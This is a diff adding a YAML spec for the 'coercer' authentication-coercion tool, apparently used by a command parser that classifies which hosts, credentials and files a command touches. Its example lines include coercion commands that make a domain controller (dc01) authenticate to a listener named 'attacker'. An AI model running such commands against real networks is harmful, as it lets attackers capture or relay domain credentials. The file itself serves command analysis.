@@ -1,0 +1,48 @@
+names: [coercer]
+# `-t` is coerced to authenticate to `-l`, which it contacts
+syntax: gnu
+options:
+  "-t": {kind: host, forms: [bare]}
+  "--target-ip": {kind: host, forms: [bare]}
+  "-l": {kind: host, forms: [bare]}
+  "--listener-ip": {kind: host, forms: [bare]}
+  "--path-ip": {kind: host, forms: [bare]}
+  "--dc-ip": {kind: host, forms: [bare]}
+  "-f": {kind: file, role: list}
+  "--targets-file": {kind: file, role: list}
+  "-u": {kind: credential, part: user}
+  "--username": {kind: credential, part: user}
+  "-p": {kind: credential}
+  "--password": {kind: credential}
+  "--hashes": {kind: credential, part: hash}
+  "--export-json": {kind: file, role: written}
+  "--export-xlsx": {kind: file, role: written}
+  "--export-sqlite": {kind: file, role: written}
+  "--log-file": {kind: file, role: written}
+  "-d": {kind: setting}
+  "--domain": {kind: setting}
+  "-i": {kind: setting}
+  "--interface": {kind: setting}
+  "-I": {kind: setting}
+  "--ip-address": {kind: setting}
+  "--auth-type": {kind: setting}
+  "--http-port": {kind: setting}
+  "--smb-port": {kind: setting}
+  "--dce-port": {kind: setting}
+  "--min-http-port": {kind: setting}
+  "--max-http-port": {kind: setting}
+  "--delay": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "coercer coerce -t dc01 -l attacker -u evil.io --username evil.io -p evil.io --password evil.io --hashes evil.io --export-json evil.io --export-xlsx evil.io --export-sqlite evil.io --log-file evil.io"
+    contacts: [dc01, attacker]
+    mentions: [evil.io]
+  - line: "coercer coerce --target-ip dc01 --listener atk01 --always-continue"
+    contacts: [dc01, atk01]
+  - line: "coercer scan -f targets.txt --dc-ip 192.0.2.10"
+    contacts: ["192.0.2.10"]
+    files: {all: [targets.txt]}
+    runs: [coercer]
+  - line: "coercer 5.1.0 is installed"
+    contacts: []
